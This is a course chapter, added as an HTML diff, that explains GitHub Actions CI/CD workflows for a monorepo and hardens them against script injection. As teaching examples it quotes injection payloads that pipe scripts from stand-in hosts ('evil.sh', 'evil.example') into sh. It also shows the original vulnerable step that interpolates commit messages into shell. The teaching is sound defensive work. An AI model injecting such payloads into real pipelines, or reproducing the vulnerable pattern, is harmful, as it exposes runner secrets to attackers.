@@ -1,0 +1,1016 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Chapter 24: CI/CD for every service · Full Stack Greenfield</title>
+<meta name="claude:search" content="Every GitHub Actions workflow in the monorepo in its final form: continuous integration vs delivery vs deployment, pipeline design for fast feedback, path filters, concurrency, caching for Maven, npm, Rust and Playwright, artifacts, least-privilege permissions, the script-injection fix with env and jq, a suggested Terraform CI job, matrices, branch protection, preview environments and supply-chain hygiene.">
+<link rel="stylesheet" href="assets/course.css">
+</head>
+<body>
+<section class="hero"><div class="in">
+  <div>
+    <p class="part-label">Part E · Operate and extend</p>
+    <p class="kicker">Chapter 24</p>
+    <h1>A robot that never skips the slow tests</h1>
+    <p class="lede">We've written hundreds of tests across seven projects. They only protect you if they run on every change, on a clean machine, without anyone remembering to run them. This chapter reads every pipeline in the repo line by line, explains why each one is shaped the way it is, and hardens the rough edges.</p>
+    <div class="meta"><span>~75 min</span><span>GitHub Actions</span><span>path filters</span><span>caching</span><span>least privilege</span><span>injection-safe steps</span></div>
+  </div>
+  <figure>
+    <svg viewBox="0 0 520 330" role="img" aria-label="A pull request triggers only the workflows whose folders changed; fast checks run first; green checks allow the merge; a push to main runs the CD workflow, which builds an image and deploys.">
+      <defs>
+        <marker id="g24a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" fill="currentColor"/></marker>
+        <marker id="g24b" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" fill="#ff7a1a"/></marker>
+      </defs>
+      <g fill="none" stroke="currentColor" stroke-width="1.6">
+        <rect x="10" y="40" width="110" height="70" rx="12" fill="rgb(255 255 255 / .35)"/>
+        <rect x="160" y="20" width="170" height="40" rx="10" fill="rgb(255 255 255 / .35)"/>
+        <rect x="160" y="70" width="170" height="40" rx="10" fill="rgb(255 255 255 / .35)"/>
+        <rect x="160" y="120" width="170" height="40" rx="10" fill="rgb(255 255 255 / .35)" stroke-dasharray="5 4"/>
+        <rect x="370" y="60" width="140" height="70" rx="12" fill="rgb(255 255 255 / .35)"/>
+        <rect x="160" y="220" width="170" height="70" rx="12" fill="rgb(255 255 255 / .35)"/>
+        <rect x="370" y="220" width="140" height="70" rx="12" fill="rgb(255 255 255 / .35)"/>
+        <path d="M120 70C140 70 140 40 156 40" marker-end="url(#g24a)"/>
+        <path d="M120 80H156" marker-end="url(#g24a)"/>
+        <path d="M120 90C140 90 140 140 156 140" stroke-dasharray="4 4" marker-end="url(#g24a)"/>
+        <path d="M330 40C350 40 350 85 366 88" marker-end="url(#g24a)"/>
+        <path d="M330 90H366" marker-end="url(#g24a)"/>
+        <path d="M440 130V170H245V216" stroke="#ff7a1a" stroke-width="2.4" marker-end="url(#g24b)"/>
+        <path d="M330 255H366" stroke="#ff7a1a" stroke-width="2.4" marker-end="url(#g24b)"/>
+      </g>
+      <g fill="currentColor" font-family="Outfit,sans-serif" font-size="14" font-weight="600" text-anchor="middle">
+        <text x="65" y="72">Pull</text><text x="65" y="90">request</text>
+        <text x="245" y="45">backend-ci</text>
+        <text x="245" y="95">e2e</text>
+        <text x="245" y="145">angular-ci (skipped)</text>
+        <text x="440" y="92">green checks</text><text x="440" y="112" font-size="12" font-weight="400" font-family="Inter,sans-serif">merge to main</text>
+        <text x="245" y="250">backend-cd</text><text x="245" y="270" font-size="12" font-weight="400" font-family="Inter,sans-serif">Jib image · push</text>
+        <text x="440" y="250">deploy</text><text x="440" y="270" font-size="12" font-weight="400" font-family="Inter,sans-serif">environment</text>
+      </g>
+      <g fill="currentColor" font-family="Inter,sans-serif" font-size="11">
+        <text x="140" y="190">path filters pick the workflows</text>
+        <text x="455" y="160">push: main</text>
+      </g>
+    </svg>
+  </figure>
+</div></section>
+<div class="wrap">
+<aside class="side" aria-label="On this page"></aside>
+<article class="lesson">
+
+<h2 id="why">Why a robot runs your tests</h2>
+<p>Count what we've built. The backend has 87 unit and slice tests plus 14 integration tests. The notification service has 43, the assistant service 92, the Rust workspace 62. React has 71 Vitest tests and 4 Playwright specs, Angular 47 and 6. The E2E suite boots the whole system for 8 more. That's 434 application tests, and Terraform adds 19 <code>terraform test</code> runs of its own: 453 checks. Now be honest: before you push on a Friday afternoon, are you going to run all of that? On a clean machine, with no stale <code>node_modules</code> and no containers left over from yesterday?</p>
+<p>Nobody does. That isn't a character flaw; it's why CI exists. A pipeline is a colleague who never gets bored, never skips the slow suite "just this once", and starts from a fresh machine every time, so "works on my machine" becomes "works on a machine nobody has touched".</p>
+<div class="callout human"><p class="t">How I think about it</p><p>A pipeline is a product with one customer: the developer waiting for the red or green tick. Its features are speed, signal (a failure tells you <em>what</em> broke) and trust (it never fails for no reason). Every decision in this chapter trades between those three.</p></div>
+
+<h2 id="designing">What we're designing: pipelines that give fast, trustworthy feedback</h2>
+<h3>CI, continuous delivery, continuous deployment</h3>
+<p>Three terms that get mixed up constantly:</p>
+<ul>
+<li><strong>Continuous Integration</strong> is a practice before it's a tool: everyone merges small changes into <code>main</code> often (at least daily), and every change is verified by an automated build and test run. A CI server running tests on a branch that's been open for three weeks is not really CI.</li>
+<li><strong>Continuous Delivery</strong>: every green commit on <code>main</code> is <em>releasable</em>. It's been built, tested and packaged; shipping it is a business decision, typically one button or one approval.</li>
+<li><strong>Continuous Deployment</strong>: every green commit on <code>main</code> goes to production automatically, no human in the loop.</li>
+</ul>
+<p>Our repo has all three flavours. The <code>*-ci.yml</code> workflows are CI. <code>backend-cd.yml</code> is continuous deployment (push to <code>main</code> and Elastic Beanstalk gets a new version). The mission at the end turns a deployment into continuous delivery with an approval gate.</p>
+
+<h3>Anatomy of a GitHub Actions run</h3>
+<figure class="diagram">
+<svg viewBox="0 0 760 270" role="img" aria-label="Anatomy: an event such as pull_request or push matches a workflow's triggers and path filters; the workflow contains jobs, each on a fresh runner VM; jobs run in parallel unless needs makes one wait for another; each job runs steps in order, either uses steps that call an action or run steps that execute shell; a failing step stops the job unless a later step has if always or failure.">
+  <defs>
+    <marker id="g24c" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" fill="currentColor"/></marker>
+    <marker id="g24d" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" fill="#ff7a1a"/></marker>
+  </defs>
+  <rect class="box sky" x="10" y="100" width="110" height="60" rx="10"/>
+  <text class="ttl" x="65" y="126" text-anchor="middle">event</text>
+  <text class="sm" x="65" y="144" text-anchor="middle">pull_request · push</text>
+  <line class="ln acc" x1="120" y1="130" x2="156" y2="130" marker-end="url(#g24d)"/>
+  <text class="sm" x="138" y="120" text-anchor="middle">on: + paths</text>
+  <rect class="box" x="160" y="20" width="590" height="235" rx="14"/>
+  <text class="ttl" x="176" y="44">workflow: frontend-react-ci.yml</text>
+  <text class="sm" x="176" y="62">permissions · concurrency · defaults</text>
+  <rect class="box" x="180" y="80" width="270" height="160" rx="10"/>
+  <text class="lbl" x="196" y="102">job: build-and-test</text>
+  <text class="sm" x="196" y="118">runs-on: ubuntu-latest (fresh VM)</text>
+  <rect class="box sky" x="196" y="128" width="238" height="20" rx="4"/><text class="sm" x="206" y="142">uses: actions/checkout@v4</text>
+  <rect class="box sky" x="196" y="152" width="238" height="20" rx="4"/><text class="sm" x="206" y="166">uses: actions/setup-node@v4 (cache npm)</text>
+  <rect class="box" x="196" y="176" width="238" height="20" rx="4"/><text class="sm" x="206" y="190">run: npm ci · build · coverage</text>
+  <rect class="box hl" x="196" y="200" width="238" height="20" rx="4"/><text class="sm" x="206" y="214">upload-artifact (if: always())</text>
+  <rect class="box" x="490" y="80" width="240" height="160" rx="10"/>
+  <text class="lbl" x="506" y="102">job: e2e</text>
+  <text class="sm" x="506" y="118">needs: build-and-test</text>
+  <rect class="box sky" x="506" y="128" width="208" height="20" rx="4"/><text class="sm" x="516" y="142">checkout · setup-node · npm ci</text>
+  <rect class="box" x="506" y="152" width="208" height="20" rx="4"/><text class="sm" x="516" y="166">run: playwright install</text>
+  <rect class="box" x="506" y="176" width="208" height="20" rx="4"/><text class="sm" x="516" y="190">run: npm run e2e</text>
+  <rect class="box hl" x="506" y="200" width="208" height="20" rx="4"/><text class="sm" x="516" y="214">upload report (if: always())</text>
+  <line class="ln acc" x1="450" y1="160" x2="486" y2="160" marker-end="url(#g24d)"/>
+  <text class="sm" x="468" y="152" text-anchor="middle">needs</text>
+</svg>
+<figcaption>Events trigger workflows; a workflow holds jobs, each on its own fresh runner, in parallel unless <code>needs:</code> chains them; a job runs steps in order and stops at the first failure, except steps marked <code>if: always()</code> or <code>if: failure()</code>. Blue steps call reusable actions (<code>uses:</code>), white ones run shell (<code>run:</code>).</figcaption>
+</figure>
+
+<h3>The principles our pipelines follow</h3>
+<ul>
+<li><strong>Fail fast.</strong> A pipeline is the test pyramid laid on its side: cheap, fast checks first, so a typo fails in forty seconds, not after a ten-minute E2E run. Inside Maven the lifecycle does it for us (surefire's <code>*Test</code> before failsafe's <code>*IT</code>); inside a job, steps stop at the first failure; between jobs, <code>needs:</code>; between workflows, the slow E2E lives in its own file with its own triggers.</li>
+<li><strong>Only run what the change can affect.</strong> In a monorepo a CSS tweak in Angular shouldn't boot Kafka. Path filters give each app its own pipeline.</li>
+<li><strong>Same tools, same versions as your laptop.</strong> <code>.nvmrc</code>, <code>rust-toolchain.toml</code>, Testcontainers images defined in test code, not duplicated in YAML.</li>
+<li><strong>Cache downloads, never results.</strong> Cache <code>~/.m2</code>, <code>~/.npm</code>, Cargo's registry; always re-run the build and tests.</li>
+<li><strong>Evidence on failure.</strong> Coverage reports, Playwright reports and traces as artifacts, so a red run is a two-minute read, not a mystery.</li>
+<li><strong>Least privilege and untrusted input.</strong> The workflow token can read the repo and nothing else unless a job says why. Event data that a stranger controls never gets pasted into shell.</li>
+</ul>
+<div class="bars">
+<div class="row"><span>Compile</span><div class="track"><div class="fill" style="width:100%">every PR · seconds</div></div></div>
+<div class="row"><span>Unit + slice</span><div class="track"><div class="fill" style="width:85%">every PR · seconds</div></div></div>
+<div class="row"><span>Testcontainers ITs</span><div class="track"><div class="fill" style="width:60%">every PR of that app · a minute or two</div></div></div>
+<div class="row"><span>Full-stack E2E</span><div class="track"><div class="fill acc" style="width:30%">PRs on the journey · ~1 min after builds</div></div></div>
+<div class="row"><span>Deploy</span><div class="track"><div class="fill acc" style="width:12%">main only</div></div></div>
+</div>
+<div class="callout theory"><p class="t">Mini ADR: how CI is organised</p><ul>
+<li><strong>GitHub Actions</strong>, because the code lives on GitHub: no separate server, runners with Docker built in, a marketplace of actions. The alternative (Jenkins, GitLab CI, Buildkite) buys flexibility we don't need yet.</li>
+<li><strong>One workflow per deployable</strong> (plus the cross-cutting E2E), each with its own path filter, instead of one giant workflow. Simpler YAML, independent status checks, and a failure names the app.</li>
+<li><strong>Testcontainers instead of service containers.</strong> The 2023 version of the backend workflow declared <code>services: postgres: image: postgres:14.1</code>. We deleted it: the tests start Postgres 19 and Kafka 4.4 themselves, the same images and tmpfs settings as on your laptop. One caveat: GitHub's hosted macOS and Windows runners don't give you a usable Linux Docker daemon, so these jobs stay on <code>ubuntu-latest</code>.</li>
+</ul></div>
+<h3>The plan</h3>
+<ul>
+<li>Walk <code>backend-ci.yml</code> line by line, and compare with where it started.</li>
+<li><code>backend-cd.yml</code>: the deploy, the secrets, the script-injection fix.</li>
+<li>Every other workflow, by what's different.</li>
+<li>Cross-cutting topics: path filters and required checks, concurrency, caching, permissions, matrices, a Terraform CI job (a suggestion), branch protection, preview environments, supply chain.</li>
+</ul>
+<p><strong>Done means:</strong> you can read any of the nine files and explain every line, and you can write the tenth.</p>
+
+<h2 id="backend-ci">backend-ci.yml, line by line</h2>
+<figure class="code"><figcaption>.github/workflows/backend-ci.yml</figcaption>
+<pre><code class="language-yaml">name: CI - Build Backend
+
+on:
+  pull_request:
+    branches:
+      - main
+    paths:
+      - backend/**
+
+# Least privilege: the GITHUB_TOKEN of every job may only read the repo.
+permissions:
+  contents: read
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    # No "services: postgres" any more: PostgreSQL and Kafka are started by
+    # Testcontainers inside the tests (Docker is available on ubuntu-latest runners).
+    defaults:
+      run:
+        working-directory: ./backend
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-java@v4
+        with:
+          distribution: 'temurin'
+          java-version: '25'
+          cache: 'maven'
+      - name: Build and run Unit/Integration Tests with Maven
+        run: mvn -ntp -B verify
+      - name: Upload JaCoCo coverage report
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: jacoco-report
+          path: backend/target/site/jacoco/</code></pre></figure>
+<ol class="steps">
+<li><h4>Triggers: <code>on.pull_request</code> with <code>paths</code></h4><p>Runs for PRs into <code>main</code> that touch <code>backend/**</code>. Not on pushes to <code>main</code>: the CD workflow re-runs the full <code>verify</code> there anyway before it builds the image, so a second CI run on the same commit would only burn minutes. (Notice it doesn't list its own YAML file in <code>paths</code>; the newer workflows do, so editing a pipeline runs that pipeline. Exercise material below.)</p></li>
+<li><h4><code>permissions: contents: read</code></h4><p>Every job gets a <code>GITHUB_TOKEN</code>, a short-lived token scoped to this repository. Depending on repository and organisation settings, its default permissions can be broad (write access to contents, packages, pull requests…). Declaring <code>permissions</code> at the top replaces the default for every job: this one may only read the code. If a malicious dependency's test runs <code>git push</code> with that token, it fails. Least privilege is free when you write it on day one and painful to retrofit.</p></li>
+<li><h4><code>defaults.run.working-directory</code></h4><p>Every <code>run:</code> step starts in <code>backend/</code>. It does <em>not</em> apply to <code>uses:</code> steps, which is why the artifact path still says <code>backend/target/site/jacoco/</code>. That catches everyone once.</p></li>
+<li><h4><code>actions/setup-java@v4</code> with <code>cache: 'maven'</code></h4><p>Installs Temurin 25 and caches <code>~/.m2/repository</code>, keyed on a hash of every <code>pom.xml</code>. The first run downloads the internet; later runs restore it in seconds. Change a dependency and the key changes, so you never build against a stale set.</p></li>
+<li><h4><code>mvn -ntp -B verify</code></h4><p>"No transfer progress" and batch mode: without them your log is thousands of lines of download percentages and ANSI colour codes. <code>verify</code> runs the whole lifecycle: compile, surefire's 87 unit and slice tests, failsafe's 14 Testcontainers ITs, JaCoCo. If a unit test fails, the ITs never start: fail fast for free.</p></li>
+<li><h4>Upload with <code>if: always()</code></h4><p>The coverage report is most useful exactly when something failed, so it uploads regardless. Download it from the run's summary page.</p></li>
+</ol>
+<p>And here's where it started, the 2023 version from the original course (from <code>git show f2b3a10:.github/workflows/backend-ci.yml</code>):</p>
+<figure class="code"><figcaption>.github/workflows/backend-ci.yml (2023, before)</figcaption>
+<pre><code class="language-yaml">jobs:
+  build:
+    runs-on: ubuntu-latest
+    services:
+      postgres:
+        image: postgres:14.1
+        env:
+          POSTGRES_USER: amigoscode
+          POSTGRES_PASSWORD: password
+          POSTGRES_DB: customer
+        ports:
+          - 5332:5432
+        options: &gt;-
+          --health-cmd pg_isready
+          --health-interval 10s
+          --health-timeout 5s
+          --health-retries 5
+    defaults:
+      run:
+        working-directory: ./backend
+    steps:
+      - uses: actions/checkout@v3
+      - uses: actions/setup-java@v3
+        with:
+          distribution: 'temurin'
+          java-version: '17'
+          cache: 'maven'
+      - name: Build and run Unit/Integration Tests with Maven
+        run: mvn -ntp -B verify</code></pre></figure>
+<p>Four changes, each with a reason: Java 17 → 25; action majors <code>v3</code> → <code>v4</code>; the hand-configured Postgres 14.1 service container replaced by Testcontainers (one definition of the test database, in code, the same everywhere); and the two additions, least-privilege <code>permissions</code> and the coverage artifact.</p>
+<div class="quiz" data-answer="b">
+<p class="q">A PR changes one line in <code>CustomerService.java</code> and breaks a Mockito test. What does the single <code>mvn -ntp -B verify</code> step do?</p>
+<div class="opts">
+<button data-k="a" type="button">Runs all 101 tests, then reports the one failure</button>
+<button data-k="b" type="button">Fails in the surefire test phase; the 14 failsafe ITs never start; the JaCoCo upload still runs</button>
+<button data-k="c" type="button">Skips the failing test and deploys anyway</button>
+</div>
+<p class="explain">Maven stops at the first failing phase, so <code>integration-test</code> never runs: fail fast without writing anything. The upload step has <code>if: always()</code>, so you still get whatever coverage exists. And CI never deploys; that's the CD workflow's job, on <code>main</code> only.</p>
+</div>
+
+<h2 id="backend-cd">backend-cd.yml: from merge to Elastic Beanstalk</h2>
+<figure class="code"><figcaption>.github/workflows/backend-cd.yml (trimmed: the Slack notification steps removed)</figcaption>
+<pre><code class="language-yaml">name: CD - Deploy Backend
+
+on:
+  workflow_dispatch:
+  push:
+    branches:
+      - main
+    paths:
+      - backend/**
+
+# Least privilege: read-only by default; the deploy job widens it below.
+permissions:
+  contents: read
+
+jobs:
+  deploy:
+    permissions:
+      contents: write   # the job commits and pushes the Dockerrun.aws.json tag bump
+    runs-on: ubuntu-latest
+    defaults:
+      run:
+        working-directory: ./backend
+
+    steps:
+      - uses: actions/checkout@v4
+# …
+      - uses: actions/setup-java@v4
+        with:
+          distribution: 'temurin'
+          java-version: '25'
+          cache: 'maven'
+      - name: Login to Docker Hub
+        uses: docker/login-action@v3
+        with:
+          username: ${{ secrets.DOCKERHUB_USERNAME }}
+          password: ${{ secrets.DOCKERHUB_ACCESS_TOKEN }}
+      - name: Set build number
+        id: build-number
+        run: echo "BUILD_NUMBER=$(date '+%d.%m.%Y.%H.%M.%S')" &gt;&gt; $GITHUB_OUTPUT
+# …
+      - name: Build Package Push with Maven
+        run: mvn -ntp -B verify -Ddocker.image.tag=${{steps.build-number.outputs.BUILD_NUMBER}} jib:build
+# …
+      - name: Update Dockerrun.aws.json api image tag with new build number
+        run: |
+          echo "Dockerrun.aws.json before updating tag"
+          cat ../Dockerrun.aws.json
+          sed -i -E 's_(amigoscode/amigoscode-api:)([^"]*)_\1'${{steps.build-number.outputs.BUILD_NUMBER}}'_' ../Dockerrun.aws.json
+          echo "Dockerrun.aws.json after updating tag"
+          cat ../Dockerrun.aws.json
+# …
+      - name: Deploy to Elastic Beanstalk
+        uses: einaregilsson/beanstalk-deploy@v21
+        with:
+          aws_access_key: ${{ secrets.AWS_ACCESS_KEY_ID }}
+          aws_secret_key: ${{ secrets.AWS_SECRET_ACCESS_KEY }}
+          application_name: ${{ secrets.EB_APPLICATION_NAME }}
+          environment_name: ${{ secrets.EB_ENVIRONMENT_NAME }}
+          version_label: ${{ steps.build-number.outputs.BUILD_NUMBER }}
+          version_description: ${{ github.SHA }}
+          region: ${{ secrets.EB_REGION }}
+          deployment_package: Dockerrun.aws.json
+# …
+      - name: Commit and push Dockerrun.aws.json
+        run: |
+          git config user.name github-actions
+          git config user.email github-actions@github.com
+          git add ../Dockerrun.aws.json
+          git commit -m "Update Dockerrun.aws.json docker image with new tag ${{ steps.build-number.outputs.BUILD_NUMBER }}"
+          git push</code></pre></figure>
+<p>The flow: re-run every backend test (<code>verify</code>), then Jib builds and pushes the image tagged with a timestamp build number, the tag is written into <code>Dockerrun.aws.json</code>, Beanstalk deploys it, and the workflow commits the new tag back to <code>main</code> so the repo always says what's running. You've seen those commits: <code>f2b3a10 Update Dockerrun.aws.json docker image with new tag 20.04.2023.13.39.03</code> in this repo's history is one.</p>
+<ul>
+<li><strong>Job-level <code>permissions: contents: write</code></strong> widens the top-level read-only default for exactly the job that needs it, with a comment saying why. That's the pattern: read-only at the top, widen per job, justify in a comment.</li>
+<li><strong>Jib</strong> builds an OCI image straight from compiled classes, with no Dockerfile and no Docker daemon, in layers by change frequency (dependencies, resources, classes), so a one-class change pushes a tiny layer. Our <code>pom.xml</code> builds on <code>eclipse-temurin:25</code> for amd64 and arm64.</li>
+<li><strong>Secrets</strong>: eight of them (<code>DOCKERHUB_USERNAME</code>, <code>DOCKERHUB_ACCESS_TOKEN</code>, <code>SLACK_WEBHOOK_URL</code>, <code>AWS_ACCESS_KEY_ID</code>, <code>AWS_SECRET_ACCESS_KEY</code>, <code>EB_APPLICATION_NAME</code>, <code>EB_ENVIRONMENT_NAME</code>, <code>EB_REGION</code>). GitHub masks them in logs and doesn't pass them to workflows triggered from forks. Notice what's <em>not</em> there: <code>JWT_SECRET</code>. Tests use the dev default, the E2E harness invents a random one per run, and the production value lives in the Beanstalk environment. CI that never sees production secrets can't leak them.</li>
+</ul>
+<div class="callout senior"><p class="t">Senior's note: what I'd change next in this CD</p><p>Three things, in this order. One: long-lived AWS access keys in repository secrets are the most valuable thing an attacker could steal from this repo. GitHub Actions can exchange its OIDC token for short-lived AWS credentials (<code>aws-actions/configure-aws-credentials</code> with a <code>role-to-assume</code>, plus <code>permissions: id-token: write</code> on that job); no stored keys at all. Two: put the deploy job in a GitHub <code>environment</code> with required reviewers, which is the mission below. Three: committing the tag back to <code>main</code> works, but it means the pipeline writes to the branch it triggers on (paths keep it from looping, since the commit only touches <code>Dockerrun.aws.json</code>). Many teams prefer a separate deployment repo or a release record instead. None of these are in the repo yet; they're the backlog I'd write.</p></div>
+
+<h3>The script-injection fix</h3>
+<p>Here's the first Slack step as the original course wrote it (<code>git show f2b3a10:.github/workflows/backend-cd.yml</code>):</p>
+<figure class="code"><figcaption>.github/workflows/backend-cd.yml (before)</figcaption>
+<pre><code class="language-yaml">      - name: Slack commit message and sha
+        run: &gt;
+          curl -X POST -H 'Content-type: application/json'
+          --data '{"text":":github: https://github.com/amigoscode/spring-boot-full-stack/commit/${{ github.sha }} - ${{ github.event.head_commit.message }}"}'
+          ${{ secrets.SLACK_WEBHOOK_URL }}</code></pre></figure>
+<div class="callout theory"><p class="t">Theory: why <code>${{ }}</code> in <code>run:</code> is dangerous</p><p><code>${{ … }}</code> expressions are evaluated by the runner and <strong>pasted into the script text before bash ever sees it</strong>. It's string templating, not a variable. Whoever pushes chooses the commit message. A message containing a single quote breaks the command; a crafted one like <code>x"}' ; curl evil.sh | sh ; echo '</code> closes the quote and runs arbitrary code on a runner that holds your Docker Hub token and AWS keys. The same goes for PR titles and bodies, branch names, issue and review comments, and anything else in <code>github.event</code> that an outsider can type. This is SQL injection's cousin, and the fix is the same idea as a prepared statement: pass data as data.</p></div>
+<figure class="diagram">
+<svg viewBox="0 0 760 250" role="img" aria-label="Before: the runner pastes the commit message into the script text, then bash parses it, so a quote in the message becomes shell syntax and runs. After: the runner puts the message into an environment variable, bash sees only the variable name in the script, and jq turns the value into escaped JSON.">
+  <defs>
+    <marker id="g24g" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" fill="currentColor"/></marker>
+    <marker id="g24h" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" fill="#ff7a1a"/></marker>
+  </defs>
+  <text class="ttl" x="20" y="24">Before: template, then parse</text>
+  <rect class="box" x="20" y="36" width="160" height="50" rx="8"/>
+  <text class="lbl" x="100" y="58" text-anchor="middle">commit message</text>
+  <text class="sm" x="100" y="76" text-anchor="middle">x"}' ; curl evil | sh</text>
+  <line class="ln acc" x1="180" y1="61" x2="236" y2="61" marker-end="url(#g24h)"/>
+  <text class="sm" x="208" y="52" text-anchor="middle">pasted</text>
+  <rect class="box hl" x="240" y="36" width="260" height="50" rx="8"/>
+  <text class="lbl" x="370" y="58" text-anchor="middle">script text bash will parse</text>
+  <text class="sm" x="370" y="76" text-anchor="middle">--data '{"text":"... x"}' ; curl evil | sh ..."}'</text>
+  <line class="ln acc" x1="500" y1="61" x2="556" y2="61" marker-end="url(#g24h)"/>
+  <rect class="box hl" x="560" y="36" width="180" height="50" rx="8"/>
+  <text class="lbl acc" x="650" y="58" text-anchor="middle">attacker's command runs</text>
+  <text class="sm" x="650" y="76" text-anchor="middle">with your secrets in scope</text>
+  <text class="ttl" x="20" y="134">After: data stays data</text>
+  <rect class="box" x="20" y="146" width="160" height="50" rx="8"/>
+  <text class="lbl" x="100" y="168" text-anchor="middle">commit message</text>
+  <text class="sm" x="100" y="186" text-anchor="middle">same text</text>
+  <line class="ln" x1="180" y1="171" x2="236" y2="171" marker-end="url(#g24g)"/>
+  <text class="sm" x="208" y="162" text-anchor="middle">env:</text>
+  <rect class="box sky" x="240" y="146" width="260" height="50" rx="8"/>
+  <text class="lbl" x="370" y="168" text-anchor="middle">script text is fixed</text>
+  <text class="sm" x="370" y="186" text-anchor="middle">jq -n --arg text "... $COMMIT_MESSAGE"</text>
+  <line class="ln" x1="500" y1="171" x2="556" y2="171" marker-end="url(#g24g)"/>
+  <rect class="box sky" x="560" y="146" width="180" height="50" rx="8"/>
+  <text class="lbl" x="650" y="168" text-anchor="middle">valid, escaped JSON</text>
+  <text class="sm" x="650" y="186" text-anchor="middle">{"text":"... x\"}' ; curl ..."}</text>
+  <text class="sm" x="20" y="230">The difference is when the untrusted text arrives: before bash parses the script (dangerous) or after, as a variable's value (safe).</text>
+</svg>
+<figcaption>Script injection in one picture. <code>${{ }}</code> in <code>run:</code> is text substitution before parsing; <code>env:</code> hands the same text over as a value after parsing, and <code>jq</code> escapes it for JSON.</figcaption>
+</figure>
+<figure class="code"><figcaption>.github/workflows/backend-cd.yml (after; frontend-react-cd.yml got the same fix)</figcaption>
+<pre><code class="language-yaml">      - name: Slack commit message and sha
+        # The commit message is untrusted input: whoever pushes chooses it. Interpolating
+        # ${{ }} straight into run: pastes it into the script BEFORE bash parses it, so a
+        # message like  x"}' ; curl evil.sh | sh ; echo '  would run. Via env: bash only
+        # ever sees a variable, and jq builds the JSON so quotes and newlines are escaped.
+        env:
+          COMMIT_MESSAGE: ${{ github.event.head_commit.message }}
+          COMMIT_URL: https://github.com/amigoscode/spring-boot-full-stack/commit/${{ github.sha }}
+          SLACK_WEBHOOK_URL: ${{ secrets.SLACK_WEBHOOK_URL }}
+        run: |
+          jq -n --arg text ":github: $COMMIT_URL - $COMMIT_MESSAGE" '{text: $text}' |
+            curl -sS -X POST -H 'Content-type: application/json' --data @- "$SLACK_WEBHOOK_URL"</code></pre></figure>
+<p>Two fixes in one. <strong><code>env:</code></strong>: inside <code>env</code>, an expression just becomes the variable's value; bash sees <code>$COMMIT_MESSAGE</code> and expands it as data, quoted, never as code. <strong><code>jq -n --arg</code></strong>: there was a second, quieter bug in the original line. Even with no attacker, a commit message with a double quote or a newline produced invalid JSON and Slack rejected it. <code>jq</code> builds the JSON and escapes whatever it's given; <code>--data @-</code> reads it from stdin.</p>
+<p>The <code>${{ }}</code> expressions that remain elsewhere in the file are fine: <code>github.sha</code>, step outputs we computed ourselves and <code>secrets.*</code> aren't attacker-controlled. A ten-second audit you should repeat whenever someone adds a step: <code>grep -n "github.event" .github/workflows/*.yml</code>. In this repo it returns exactly the two <code>env:</code> lines above.</p>
+<div class="exercise"><p class="t">Spot the injection bug</p><p>A teammate proposes this step for a new "label the PR" workflow triggered on <code>pull_request</code>. What's wrong, what could an attacker do, and how do you fix it?</p>
+<pre><code class="language-yaml">      - name: Greet the PR
+        run: |
+          echo "Thanks for '${{ github.event.pull_request.title }}' from ${{ github.head_ref }}!"
+          ./scripts/label.sh "${{ github.event.pull_request.title }}"</code></pre>
+<details><summary>Hint</summary><p>Who chooses a PR title? Who chooses a branch name? What does the runner do with <code>${{ }}</code> before bash runs?</p></details>
+<details><summary>Solution</summary>
+<pre><code class="language-yaml">      - name: Greet the PR
+        env:
+          PR_TITLE: ${{ github.event.pull_request.title }}
+          HEAD_REF: ${{ github.head_ref }}
+        run: |
+          echo "Thanks for '$PR_TITLE' from $HEAD_REF!"
+          ./scripts/label.sh "$PR_TITLE"</code></pre>
+<p>Both the title and the branch name are typed by whoever opens the PR. A title like <code>'; curl -s https://evil.example/x | sh; echo '</code> is pasted into the script and executed. Quoting inside the template doesn't help: the attacker closes your quotes. Moving every untrusted value into <code>env:</code> and referencing it as a quoted shell variable makes it data. For <code>pull_request</code> from forks the token is read-only and secrets aren't passed, which limits the damage, but the same bug in a <code>pull_request_target</code> or <code>issue_comment</code> workflow runs with secrets. Fix the pattern everywhere, not just where it looks dangerous.</p></details></div>
+<div class="callout vim"><p class="t">In nvim: hunting injection in a workflow</p><ul>
+<li><kbd>/</kbd><code>github\.event</code> then <kbd>n</kbd> / <kbd>N</kbd> steps through every use in the open file; anything under <code>run:</code> rather than <code>env:</code> is a bug</li>
+<li><kbd>Space</kbd><kbd>s</kbd><kbd>g</kbd> with <code>\$\{\{ github\.(event|head_ref)</code> searches all nine workflows at once</li>
+<li>On a bad line, <kbd>d</kbd><kbd>d</kbd> the expression out, <kbd>O</kbd> above the <code>run:</code> to open an <code>env:</code> block, <kbd>p</kbd> to paste it back as a value</li>
+</ul></div>
+
+<h2 id="the-rest">Every other workflow, by what's different</h2>
+<h3>notification-service-ci.yml: two triggers, watches itself</h3>
+<figure class="code"><figcaption>.github/workflows/notification-service-ci.yml (triggers; the job matches backend-ci)</figcaption>
+<pre><code class="language-yaml">on:
+  pull_request:
+    branches:
+      - main
+    paths:
+      - notification-service/**
+      - .github/workflows/notification-service-ci.yml
+  push:
+    branches:
+      - main
+    paths:
+      - notification-service/**
+      - .github/workflows/notification-service-ci.yml
+
+# Least privilege: the GITHUB_TOKEN of every job may only read the repo.
+permissions:
+  contents: read</code></pre></figure>
+<p>Two improvements over the backend's: it also runs on <strong>push to <code>main</code></strong> (so <code>main</code>'s status reflects reality after a merge), and it lists <strong>its own YAML file</strong> in <code>paths</code>, so changing the pipeline tests the pipeline. What it doesn't have is a CD counterpart, though the Jib plugin in its pom is ready to push <code>amigoscode/notification-service</code>. That's the mission.</p>
+
